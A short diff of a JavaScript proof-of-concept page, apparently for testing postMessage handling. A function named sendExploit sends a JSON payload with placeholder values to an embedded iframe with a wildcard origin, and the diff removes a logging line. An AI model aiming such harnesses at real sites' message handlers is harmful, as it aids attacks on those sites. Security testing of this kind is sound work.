@@ -25,7 +25,6 @@
     function sendExploit() {
         payload = {"key1":"val1","key2":"val2"};
         target.postMessage(JSON.stringify(payload),"*");
-        console.log("sended!")
     }
     var target = document.getElementsByTagName("iframe")[0].contentWindow;
     setTimeout(sendExploit,3000); // wait 3 seconds to allow the page to load
